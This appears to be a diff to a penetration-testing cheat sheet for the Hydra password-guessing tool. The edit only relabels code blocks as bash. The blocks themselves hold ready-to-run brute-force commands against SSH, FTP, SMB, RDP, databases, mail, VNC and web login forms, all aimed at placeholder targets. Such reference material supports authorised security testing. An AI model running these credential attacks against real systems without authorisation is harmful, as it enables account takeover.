@@ -106,55 +106,55 @@ Hydra submits username and password candidates to network authentication service
 <summary>Network Protocols</summary>
 
 {% code title="SSH brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l root -P wordlist.txt ssh://10.10.10.10
 ```
 {% endcode %}
 
 {% code title="FTP brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt ftp://10.10.10.10
 ```
 {% endcode %}
 
 {% code title="SMB brute force (Windows shares)" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt smb://10.10.10.10
 ```
 {% endcode %}
 
 {% code title="RDP brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l administrator -P wordlist.txt rdp://10.10.10.10
 ```
 {% endcode %}
 
 {% code title="WinRM brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt 10.10.10.10 winrm
 ```
 {% endcode %}
 
 {% code title="MySQL brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt 10.10.10.10 mysql
 ```
 {% endcode %}
 
 {% code title="MSSQL brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt 10.10.10.10 mssql
 ```
 {% endcode %}
 
 {% code title="SMTP email authentication brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt smtp://10.10.10.10
 ```
 {% endcode %}
 
 {% code title="VNC brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l root -P wordlist.txt 10.10.10.10 vnc
 ```
 {% endcode %}
@@ -166,31 +166,31 @@ hydra -l root -P wordlist.txt 10.10.10.10 vnc
 <summary>HTTP Form Attacks</summary>
 
 {% code title="HTTP POST form — failure string detection" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt 10.10.10.10 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials"
 ```
 {% endcode %}
 
 {% code title="HTTP POST form — success string detection" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt 10.10.10.10 http-post-form "/login:username=^USER^&password=^PASS^:S=Welcome"
 ```
 {% endcode %}
 
 {% code title="HTTP GET form brute force" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt 10.10.10.10 http-get-form "/login:user=^USER^&pass=^PASS^:F=error"
 ```
 {% endcode %}
 
 {% code title="HTTP POST form with session cookie" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt 10.10.10.10 http-post-form "/login:user=^USER^&pass=^PASS^:F=Invalid:H=Cookie\: PHPSESSID=abc123"
 ```
 {% endcode %}
 
 {% code title="HTTP form on non-standard port" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt -s 8080 10.10.10.10 http-post-form "/login:user=^USER^&pass=^PASS^:F=error"
 ```
 {% endcode %}
@@ -202,13 +202,13 @@ hydra -l admin -P wordlist.txt -s 8080 10.10.10.10 http-post-form "/login:user=^
 <summary>HTTPS &amp; Proxy</summary>
 
 {% code title="HTTPS POST form" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt https-post-form "target.com/login:user=^USER^&pass=^PASS^:F=error"
 ```
 {% endcode %}
 
 {% code title="HTTPS with full URL" overflow="wrap" %}
-```text
+```bash
 hydra -l admin -P wordlist.txt -u https://target.com http-post-form "/login:user=^USER^&pass=^PASS^:F=error"
 ```
 {% endcode %}
